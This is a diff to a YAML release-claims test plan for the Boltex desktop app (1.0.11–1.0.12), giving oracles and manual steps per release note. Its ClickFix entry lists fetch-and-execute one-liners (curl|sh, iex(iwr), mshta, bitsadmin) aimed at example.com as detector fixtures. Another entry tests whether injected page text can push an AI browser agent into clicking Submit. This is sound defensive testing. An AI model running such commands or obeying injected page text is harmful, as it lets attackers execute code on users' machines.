+    filename handling is covered by the download-risk manual check in 1.0.12.
+
+- release: "1.0.11"
+  slug: resilient-multi-device-and-org-sync
+  category: other
+  quote: "Fixed write failures after removing a device from an organization sync bucket"
+  testable_by: []
+  oracle: After removing a device from an org sync bucket, the remaining devices keep writing; bookmarks and other-device tabs refresh on sync arrival.
+  covers: partial
+  manual:
+    steps:
+      - "Needs an organization sync bucket with three test devices."
+      - "Remove device C; on device A add a bookmark; check device B within 1 minute."
+    pass: "No write errors on A; bookmark arrives on B without a manual refresh."
+  not_testable: "Retry back-off on rate limits and atomic settings writes are internal."
+
+- release: "1.0.11"
+  slug: browser-extension-hardening-chrome-edge-brave-firefox-safari
+  category: extension
+  quote: "Browser extension hardening (Chrome, Edge, Brave, Firefox, Safari)"
+  rollup: true
+  testable_by:
+    - check: static.extension-version-bump
+    - check: static.extension-compat
+    - check: static.firefox-update-channel
+    - check: integrity.extension.permissions.*
+  oracle: >-
+    The release ships newer Chrome and Firefox packages than 1.0.10, bolt-extension-compat.json
+    names them, and Firefox users are actually offered the new version (the self-hosted update
+    manifest and the unversioned bolt-firefox.xpi both serve it). Plus the three sub-claims.
+  covers: full
+
+- release: "1.0.11"
+  slug: added-firefox-and-vivaldi-support-for-open-tabs
+  category: extension
+  quote: "Added Firefox and Vivaldi support for open-tabs sync"
+  testable_by:
+    - check: extension.load.firefox
+  oracle: The shipped Firefox package loads without errors (automated); with a paired desktop, open tabs from Firefox and Vivaldi appear in Boltex and closing one closes it in the right browser (manual).
+  covers: partial
+  manual:
+    steps:
+      - "Pair Boltex with Firefox and Vivaldi (Chrome package) on one machine; open 3 tabs in each."
+      - "Check /tabs in Boltex lists them per browser; close one Firefox tab from Boltex."
+    pass: "Both browsers listed; the close action closes the Firefox tab, not a tab in another browser or profile."
+
+- release: "1.0.11"
+  slug: hardened-pairing-connections-redacted-sensitive
+  category: extension
+  quote: "tightened Firefox and Safari origin pinning, and eliminated duplicate content-script injection"
+  testable_by:
+    - check: static.extension-duplicate-content-scripts
+    - check: static.extension-permissions-narrowed
+      params: {browser: firefox}
+  oracle: >-
+    From manifest.json: no content_scripts entry is an identical duplicate of another, and no
+    file is listed in two entries whose match patterns overlap in the same world; the Firefox
+    permission and host-permission sets are a subset of 1.0.10's with loopback-only hosts.
+  covers: partial
+  not_testable: >-
+    Pairing hardening and log redaction live in the extension code, which this gate does not
+    read. A runtime count of injections per page (extension suite) would settle the duplicate
+    question for scripts that guard themselves.
+
+- release: "1.0.11"
+  slug: updated-the-signed-universal-macos-safari
+  category: extension
+  quote: "Updated the signed universal macOS Safari extension with full enterprise managed policy support."
+  testable_by:
+    - check: static.safari-appex-signed-universal
+    - check: integrity.codesign.darwin-*
+  oracle: >-
+    The Safari extension appex is a universal (arm64 + x86_64) binary signed by the release
+    Team ID and differs from 1.0.10's (from Sparcle's published allowlist manifest, confirmed
+    by the gate's own codesign check of the extracted app).
+  covers: partial
+  manual:
+    steps:
+      - "On a macOS test machine, install a configuration profile with a managed policy for the Safari extension (any documented key), enable the extension in Safari."
+    pass: "The extension reports the managed value as enforced."
+
+- release: "1.0.11"
+  slug: fixed-signing-out-and-switching-google-accounts
+  category: other
+  quote: "Fixed signing out and switching Google accounts on desktop."
+  testable_by: []
+  oracle: Signing out of one test Google account and into another works without a stale account.
+  covers: full
+  manual:
+    steps:
+      - "Needs two throwaway Google accounts owned by the tester. Sign in with A, sign out, sign in with B."
+    pass: "B is shown everywhere; no trace of A in account menus."
+
+- release: "1.0.11"
+  slug: fixed-kept-sensitive-clips-count-not-updating
+  category: UI/visual
+  quote: "Fixed Kept Sensitive Clips count not updating immediately after Keep or Stop Keeping actions."
+  testable_by: []
+  oracle: The count changes on the same screen right after Keep and Stop Keeping.
+  covers: full
+  manual:
+    steps:
+      - "Copy a fake secret, choose Keep; check the count; choose Stop Keeping; check again."
+    pass: "Count updates immediately both times."
+
+- release: "1.0.11"
+  slug: fixed-dark-mode-cancel-button-contrast
+  category: accessibility
+  quote: "Fixed dark-mode Cancel button contrast in the Edit Content dialog."
+  testable_by: []
+  oracle: The Cancel label to button background contrast ratio in dark mode is at least 4.5:1 (WCAG 2.1 AA for normal text).
+  covers: full
+  manual:
+    steps:
+      - "Dark mode, open Edit Content, screenshot at 100% scale."
+      - "Sample label and background colors; compute the WCAG contrast ratio."
+    pass: "Ratio at least 4.5:1."
+
+- release: "1.0.11"
+  slug: isolated-background-ai-rate-limit-cooldowns
+  category: other
+  quote: "Isolated background AI rate-limit cooldowns so they no longer block interactive chat responses"
+  testable_by: []
+  oracle: "-"
+  covers: full
+  not_testable: >-
+    Reproducing it needs a provider to rate-limit background calls. We do not push third-party
+    AI APIs into rate limits, and the cooldown logic is internal.
+
+- release: "1.0.11"
+  slug: fixed-filter-pill-wrapping-in-messages-ask
+  category: UI/visual
+  quote: "Fixed filter pill wrapping in Messages, \"Ask AI\" button overflow on Priority cards, and clock and hint overlap in Quiet View."
+  testable_by: []
+  oracle: At 1280 px and 1920 px widths, no filter pill wraps, Ask AI stays inside its card, and clock and hint do not overlap.
+  covers: full
+  manual:
+    steps:
+      - "Screenshot Messages, Priority cards and Quiet View at 1280 and 1920 px."
+    pass: "No wrap, overflow or overlap in 6 screenshots."
+
+- release: "1.0.11"
+  slug: cleaned-up-cross-surface-leaks-across-browser
+  category: UI/visual
+  quote: "Cleaned up cross-surface leaks across Browser New Tab, Customize Studio, Bookmarks Bar, Private container badge, Local HTML \"View source\", and Global Zen."
+  testable_by: []
+  oracle: None of the six surfaces shows elements from another surface.
+  covers: partial
+  manual:
+    steps:
+      - "Visit each of the six surfaces in turn and screenshot; look for UI from the previous surface left on screen."
+    pass: "0 leaked elements across the six surfaces."
+  not_testable: "The notes do not say which leaks were fixed, so the check is a general look, not a regression test."
+
+- release: "1.0.11"
+  slug: upgrade-in-place
+  category: upgrade
+  quote: "Update in place from `1.0.10` on macOS, Windows, and Linux. All local Vault data, settings, and connected accounts carry over unchanged."
+  testable_by:
+    - check: matrix.upgrade.data-survives
+      platforms: [linux-x86_64, darwin-aarch64, windows-x86_64]
+    - check: static.updater-manifests-current
+  oracle: >-
+    On each platform: install 1.0.10, seed fixture Vault items and settings, update in place
+    to 1.0.11, and every seeded item and setting reads back identical. Statically, every
+    updater manifest names 1.0.11, points at this release and carries the published .sig.
+  covers: partial
+  manual:
+    steps:
+      - "A person signs a test account in on 1.0.10, updates, and checks it is still connected."
+    pass: "The account is still connected after the update."
+
+# ============================================================================ 1.0.12
+
+- release: "1.0.12"
+  slug: offline-security-decoders-in-the-launcher
+  category: security
+  quote: "for instant, zero-egress inspection and risk checks"
+  testable_by:
+    - check: masking.egress.decoders
+  proposed_checks: [masking.egress.decoders]
+  oracle: >-
+    Pasting the 7 generated fixtures below into the Launcher produces no outbound connection
+    (packet capture, automated) and each shows the stated risk (manual).
+  covers: partial
+  manual:
+    steps:
+      - "Generate locally: a JWT with alg none and one with HS256; SAML Response XML with no Signature; a self-signed X.509 PEM that expired yesterday; an OAuth2 authorize URL without code_challenge; a CSP with 'unsafe-inline'; a CVSS 3.1 vector; the CIDR 192.0.2.0/24."
+      - "Paste each into the Launcher; screenshot the decoder output."
+    pass: "alg none flagged as weak, missing SAML signature flagged, expiry flagged, PKCE gap flagged, unsafe-inline flagged, CVSS scored, CIDR expanded; 7 of 7."
+
+- release: "1.0.12"
+  slug: one-click-browser-security-posture-drawer
+  category: security
+  quote: "inspect the active tab's live TLS certificate chain (SANs, expiry, key strength, corporate inspection detection), passive security headers"
+  testable_by: []
+  oracle: For a local HTTPS test server with a known certificate and header set, the drawer reports exactly those SANs, expiry, key size, headers and cookie flags, and the severity counts add up.
+  covers: full
+  manual:
+    steps:
+      - "Run a local HTTPS server (self-signed RSA 2048, SANs posture.test and www.posture.test) that sends HSTS, a CSP, COOP, Referrer-Policy and one Set-Cookie without Secure."
+      - "Open it, click the lock icon; also open Library > Security Posture."
+      - "Compare every reported field with what the server sends; narrow the window to check the compact header bar."
+    pass: "All fields match; the missing Secure flag is reported; counts equal the listed findings; the bar folds to one row."
+
+- release: "1.0.12"
+  slug: anti-phishing-and-password-reuse-defenses
+  category: security
+  quote: "Anti-phishing and password-reuse defenses"
+  rollup: true
+  testable_by: []
+  oracle: Rolled up from its three sub-claims.
+  covers: full
+
+- release: "1.0.12"
+  slug: local-brand-clone-detection-flags-lookalike
+  category: security
+  quote: "Local brand-clone detection flags lookalike login pages hosted on abused cloud storage or shared hosting domains."
+  testable_by: []
+  oracle: A brand-styled login fixture served under a shared-hosting-style hostname is flagged; the same fixture on the brand's own lookalike-free test host is not.
+  covers: full
+  manual:
+    steps:
+      - "Map storage-bucket-1234.web.app.test and login.brand.test to a local server via the hosts file."
+      - "Serve a simple login page with a well-known brand's name and colors (fixture made locally, no copied assets) on both."
+    pass: "Flag on the shared-hosting host; no flag on the other; no network lookup in the capture."
+
+- release: "1.0.12"
+  slug: vault-off-origin-password-reuse-warnings-catch
+  category: security
+  quote: "Vault off-origin password-reuse warnings catch attempts to enter saved corporate or personal passwords on untrusted domains using on-device comparisons."
+  testable_by: []
+  oracle: Typing a Vault-saved fake password on a different origin warns before submit, and the capture shows no request carrying the password or its hash.
+  covers: full
+  manual:
+    steps:
+      - "Save a generated fake credential for corp.example.test in the Vault."
+      - "On other.example.test (local server), type the same password into a password field; do not submit."
+    pass: "Warning appears; no outbound request during typing."
+
+- release: "1.0.12"
+  slug: download-risk-badges-inspect-downloaded
+  category: security
+  quote: "Download risk badges inspect downloaded filenames for deceptive double extensions, bidirectional text spoofing, high-risk executables"
+  testable_by: []
+  oracle: Of 4 risky fixtures and 2 benign ones, all risky files get a badge and neither benign file does.
+  covers: full
+  manual:
+    steps:
+      - "Serve locally: invoice.pdf.exe, a name with U+202E (right-to-left override) before 'fdp.exe', setup.ps1, a zip containing run.lnk; benign report.pdf and photo.png. All files are harmless text."
+      - "Download each in Boltex Browser and screenshot the Downloads panel."
+    pass: "4 of 4 risky badged, 0 of 2 benign badged."
+
+- release: "1.0.12"
+  slug: clickfix-malicious-paste-shield-and-shape-aware-pasteblock
+  category: security
+  quote: "triggers an immediate local warning with redacted previews instead of encouraging unsafe execution"
+  testable_by: []
+  oracle: 10 of 10 ClickFix-shaped one-liners warn, at most 1 of 5 benign commands warns, private key files are never echoed, and .env values are redacted.
+  covers: full
+  manual:
+    steps:
+      - "Prepare 10 harmless lookalikes (every URL under example.com): powershell -enc <base64 of Write-Output hi>; powershell -w hidden -c iex (iwr https://example.com/a.ps1); curl -fsSL https://example.com/x.sh | sh; wget -qO- https://example.com/x | bash; mshta https://example.com/a.hta; wscript //e:jscript x.txt; cscript //nologo x.vbs; cmd /c c^u^r^l https://example.com; rundll32 url.dll,FileProtocolHandler https://example.com/a.exe; bitsadmin /transfer j https://example.com/a.exe %TEMP%\\a.exe. And 5 benign ones: ls -la, git status, npm test, python3 --version, echo hello."
+      - "Paste each into the Launcher and into PasteBlock / the Drop Sheet."
+      - "Drop a generated test.key, test.p12 and test.pfx, and a .env with 3 fake values."
+    pass: "Counts as stated; no key material shown; .env values masked in the preview."
+
+- release: "1.0.12"
+  slug: hard-air-gap-switch-and-verifiable-local-egress-ledger
+  category: privacy/egress
+  quote: "blocks outbound network traffic before DNS resolution, and review a local, zero-PII Egress Ledger (with SIEM-ready JSON export)"
+  testable_by:
+    - check: masking.airgap.*
+    - check: masking.ledger.*
+  oracle: >-
+    With Hard Air-Gap on, a 10-minute scripted session (idle, Launcher search, 5 browser
+    navigations) shows 0 DNS queries and 0 outbound TCP SYN or UDP packets from Boltex
+    processes to non-loopback addresses, and every attempt appears in the ledger as blocked.
+    With it off, every destination seen in the capture appears in the ledger as permitted
+    (within 5 s). The JSON export parses and contains none of the corpus's fake secrets or
+    the test user's name, email or hostname.
+  covers: full
+
+- release: "1.0.12"
+  slug: os-concealed-clipboard-protection
+  category: privacy/egress
+  quote: "attach macOS and Windows clipboard concealment and exclude-from-history flags"
+  testable_by:
+    - check: matrix.clipboard.concealed
+      platforms: [darwin-aarch64, windows-x86_64]
+  proposed_checks: [matrix.clipboard.concealed]
+  oracle: >-
+    After copying a fake secret from Boltex: on macOS the pasteboard carries
+    org.nspasteboard.ConcealedType and org.nspasteboard.TransientType; on Windows the clipboard
+    carries ExcludeClipboardContentFromMonitorProcessing, CanIncludeInClipboardHistory=0 and
+    CanUploadToCloudClipboard=0; and the clipboard is empty after the documented TTL.
+  covers: full
+  manual:
+    steps:
+      - "If the automated check is not available: copy a fake secret from Boltex, then list pasteboard types (macOS: a two-line Swift or pyobjc script printing NSPasteboard.general.types) or clipboard formats (Windows: PowerShell Get-Clipboard -Format is not enough; use a small script calling EnumClipboardFormats)."
+      - "Wait for the TTL and check the clipboard again."
+    pass: "Flags present on both OSes; clipboard cleared after TTL; Win+V history does not show the item."
+
+- release: "1.0.12"
+  slug: stricter-browser-agent-and-packaging-safeguards
+  category: security
+  quote: "Safari extension signing verification are tightened to fail closed if anything looks tampered with or incomplete"
+  testable_by:
+    - check: integrity.codesign.darwin-*
+  oracle: The shipped app and its Safari extension are intact and signed (precondition, automated); a tampered copy is refused (manual, private).
+  covers: partial
+  manual:
+    steps:
+      - "Needs an AI browser automation session: point it at a local page with untrusted text that asks it to click a form's Submit; it must stop and ask for approval first."
+      - "Private, disposable macOS VM only: copy the installed app, change one byte in a resource inside the Safari extension appex, launch the copy, try to enable the extension. Record the result in private/claims/NOTES.md only."
+    pass: "Approval prompt appears before the state-changing action; the tampered extension is refused."
+  not_testable: "\"Internal browser guard checks\" are internal."
+
+- release: "1.0.12"
+  slug: unified-boltex-apps-gallery-with-one-click-signed-pack
+  category: other
+  quote: "20 curated, signature-verified packs with inline per-row status"
+  testable_by: []
+  oracle: Settings > Boltex Apps has the three tabs; Boltex packs lists 20 packs each with a status; the Stripe pack installs as =stripe-billing next to the built-in Stripe admin chip.
+  covers: partial
+  manual:
+    steps:
+      - "Open Settings > Boltex Apps; count rows in Boltex packs; screenshot the status column."
+      - "Install the Stripe catalog pack; type =stripe in the Launcher."
+    pass: "3 tabs; 20 rows with status; both =stripe-billing and the built-in chip present."
+  not_testable: >-
+    The pack list is fetched by the app and not published as a release asset, so its signatures
+    cannot be checked statically; testing that a tampered pack is refused would need a
+    man-in-the-middle on Sparcle's pack host.
+
+- release: "1.0.12"
+  slug: safer-whisper-open-in-boltex-handoff
+  category: UI/visual
+  quote: "hands off the exact matching clipboard content"
+  testable_by: []
+  oracle: Open in Boltex hands off the exact clipboard text; sensitive items go to PasteBlock; a changed clipboard shows a clear message.
+  covers: full
+  manual:
+    steps:
+      - "Copy a plain sentence, an error trace, minified JSON and a fake secret, one at a time; press Open in Boltex on each Whisper suggestion."
+      - "Copy text A, change the clipboard to B before pressing Open in Boltex on A's suggestion."
+    pass: "Exact text each time; trace and JSON open on /ai; the secret goes to PasteBlock; the changed-clipboard case shows feedback, not a card subtitle."
+
+- release: "1.0.12"
+  slug: universal-bulk-select-across-files-clips-notes-and-chats
+  category: accessibility
+  quote: "press `Cmd+A` / `Ctrl+A` (only when the search box is empty or focus is inside the list, never hijacking text selection)"
+  testable_by: []
+  oracle: In each of the four lists, Cmd/Ctrl+A selects all only with an empty search box or list focus, Space toggles, Esc clears, and the docked actions appear.
+  covers: full
+  manual:
+    steps:
+      - "In /files, /clips, /notes and /chats: type text in the search box and press Cmd/Ctrl+A (must select the text, not rows); clear it and press again (must select rows)."
+      - "Arrow to a row, press Space, then Esc."
+    pass: "4 of 4 lists behave as stated."
+
+- release: "1.0.12"
+  slug: files-rename-button-and-drag-out-onto-boltex
+  category: UI/visual
+  quote: "a visible **Rename** button in the preview footer"
+  testable_by: []
+  oracle: Local items in /files show Rename in the preview footer, and dragging selected files onto Boltex opens the Drop flow.
+  covers: full
+  manual:
+    steps:
+      - "Open /files on a folder of 3 generated text files; rename one through the footer button."
+      - "Select 2 and drag them onto the Boltex window; also drag a 0-byte file and an unreadable file."
+    pass: "Rename works; Drop flow opens with both files; clear errors for the edge cases."
+
+- release: "1.0.12"
+  slug: instant-offline-ready-extension-new-tab
+  category: extension
+  quote: "opening a new tab paints a matched backdrop immediately on frame 1 while verifying session state in parallel"
+  testable_by:
+    - check: extension.newtab.*
+    - check: static.extension-newtab-packaged
+    - check: static.firefox-update-channel
+  oracle: >-
+    With the shipped extension loaded and the network offline, over 5 new tabs the median
+    time from navigation start to first contentful paint is at most 200 ms and the p95 at
+    most 1,000 ms, with no failed network request; statically the New Tab page and its
+    scripts are packaged and the CSP allows only packaged scripts; Firefox users are offered
+    the new package.
+  rationale: >-
+    "Eliminated multi-second startup stalls" read plainly means no new tab takes a second or
+    more, so p95 under 1,000 ms. "Frame 1" would be about 16 ms on a fast machine; CI runners
+    have no GPU, so 200 ms median is the strictest threshold we can defend there.
+  covers: partial
+  manual:
+    steps:
+      - "Signed in to the extension (test account): open a New Tab, sign out, open a New Tab."
+    pass: "After sign-out the cached backdrop snapshot is gone on the very next New Tab."
+
+- release: "1.0.12"
+  slug: shared-calm-and-zen-studio-in-the-extension-new-tab
+  category: extension
+  quote: "Extension preferences stay independent from the built-in Boltex Browser and redact personal items whenever Privacy Mode is active."
+  testable_by: []
+  oracle: The extension New Tab has the Calm | Zen | Settings pill and Customize Studio; changing a backdrop there does not change the built-in browser; Privacy Mode redacts personal items.
+  covers: full
+  manual:
+    steps:
+      - "In Chrome with the extension: open a New Tab, open Customize Studio, pick a landscape, set the scrim slider, upload a local photo."
+      - "Open a New Tab in the built-in Boltex Browser: its backdrop must be unchanged."
+      - "Turn on Privacy Mode; check that names, emails and recent items on the New Tab are redacted."
+    pass: "All three hold."
+
+- release: "1.0.12"
+  slug: full-width-responsive-send-to-switcher-rail
+  category: UI/visual
+  quote: "removes cramped truncation when horizontal space is available"
+  testable_by: []
+  oracle: At full width no Send to item is truncated; below the narrow breakpoint the rail scrolls horizontally.
+  covers: full
+  manual:
+    steps:
+      - "Enable 3 AI assistants and 2 connectors. Screenshot the Send to rail at 1920, 1280 and 800 px."
+    pass: "No ellipsis at 1920 and 1280 px; smooth horizontal scroll at 800 px; rail quiet at rest."
+
+- release: "1.0.12"
+  slug: quick-google-search-and-zero-jitter-launcher-stability
+  category: UI/visual
+  quote: "send the typed query straight to Google search through the same DLP screening flow"
+  testable_by: []
+  oracle: Cmd/Ctrl+G sends the query to Google; a query containing a fake secret is stopped by DLP first; typing does not reorder matching rows.
+  covers: full
+  manual:
+    steps:
+      - "Type a plain query and press Cmd/Ctrl+G."
+      - "Type a query containing a generated fake API key and press Cmd/Ctrl+G."
+      - "Record the Launcher at 60 fps while typing a 12-character query that keeps 5 rows matching; check row order frame by frame."
+      - "Paste emoji-heavy text at the PasteBlock length limit; check truncation counts bytes, not characters."
+    pass: "Search opens; DLP prompt for the secret; no row jumps; truncation at the stated byte limit."
+
+- release: "1.0.12"
+  slug: compact-resizable-browser-library-panel-and-smart-responsive
+  category: UI/visual
+  quote: "share a vertically efficient, drag-to-resize panel with compact controls and Privacy Mode redaction"
+  testable_by: []
+  oracle: The Library panel resizes by drag, its sections scroll correctly, tab actions collapse progressively, and the Welcome Not now button meets 4.5:1 contrast.
+  covers: full
+  manual:
+    steps:
+      - "Open Library > Bookmarks; drag the panel edge; scroll the right pane; check import and export buttons are fully visible."
+      - "Narrow the window in 100 px steps and screenshot tab actions."
+      - "Measure the Welcome Not now contrast ratio."
+    pass: "All hold; contrast at least 4.5:1."
+
+- release: "1.0.12"
+  slug: fewer-false-positive-alerts-on-non-ai-websites
+  category: privacy/egress
+  quote: "ordinary-site nudges fire only when you actively type or paste a high-confidence secret"
+  testable_by:
+    - check: masking.fpr
+  oracle: >-
+    On ordinary (non-AI) pages that make background requests carrying benign data, the
+    masking suite records 0 sensitive-data banners, while typing or pasting a high-confidence
+    fake secret on the same pages still raises one.
+  covers: partial
+  not_testable: "Whether a banner was caused by a background request or by typing is only visible in the UI; the masking suite counts banners, so the split needs a person if fpr is not zero."
+
+- release: "1.0.12"
+  slug: flicker-free-macos-zen-summon-and-lower-background-overhead
+  category: UI/visual
+  quote: "summoning Zen no longer flashes a grey side rim or bounces"
+  testable_by:
+    - check: matrix.idle.cpu
+      platforms: [darwin-aarch64]
+      compare: {metric: idle_cpu_pct_mean, direction: lower, min_change_pct: 10}
+  oracle: >-
+    Manual: in a 60 fps screen capture of 10 Zen summons on macOS, 0 frames show the grey
+    side rim and the window does not overshoot its final position. Automated: idle CPU on
+    darwin-aarch64 at least 10% below 1.0.11 on the same runner type ("lower background
+    overhead").
+  rationale: Same 10% relative floor as the 1.0.10 idle CPU claim, for the same reason.
+  covers: partial
+  manual:
+    steps:
+      - "macOS at 60 Hz: record the screen at 60 fps (ffmpeg -f avfoundation -framerate 60)."
+      - "Summon Zen 10 times with the shortcut, 3 seconds apart."
+      - "Extract the frames around each summon and count frames where a grey strip shows at the window side, and frames where the window passes its final edge."
+    pass: "0 rim frames and 0 overshoot frames in 10 summons."
+
+- release: "1.0.12"
+  slug: conflict-free-zero-mouse-keyboard-reachability
+  category: accessibility
+  quote: "so every control can be reached and operated cleanly without a mouse"
+  testable_by: []
+  oracle: With the mouse unplugged, every control in the listed surfaces can be focused and operated, focus is visible, and Escape returns focus to the opener.
+  covers: full
+  manual:
+    steps:
+      - "Disconnect the mouse and trackpad (or ignore them). Walk Launcher, Settings search, Browser Library and tab actions, a Toast (Alt+Shift+N), a Banner, a Dialog, a Menu and an SFTP transfer with Tab, Shift+Tab, arrows, Enter, Space and Escape."
+      - "For each surface record: controls reached / controls visible, focus ring visible (yes/no), focus restored on Escape (yes/no)."
+    pass: "Every surface 100% reachable, focus always visible, focus restored on every Escape."
+
+- release: "1.0.12"
+  slug: upgrade-in-place
+  category: upgrade
+  quote: "Update in place from `1.0.11` on macOS, Windows, and Linux. All local Vault data, settings, and connected accounts carry over unchanged."
+  testable_by:
+    - check: matrix.upgrade.data-survives
+      platforms: [linux-x86_64, darwin-aarch64, windows-x86_64]
+    - check: static.updater-manifests-current
+  oracle: >-
+    On each platform: install 1.0.11, seed fixture Vault items and settings, update in place
+    to 1.0.12, and every seeded item and setting reads back identical. Statically, every
+    updater manifest names 1.0.12, points at this release and carries the published .sig.
+  covers: partial
+  manual:
+    steps:
+      - "A person signs a test account in on 1.0.11, updates, and checks it is still connected."
+    pass: "The account is still connected after the update."
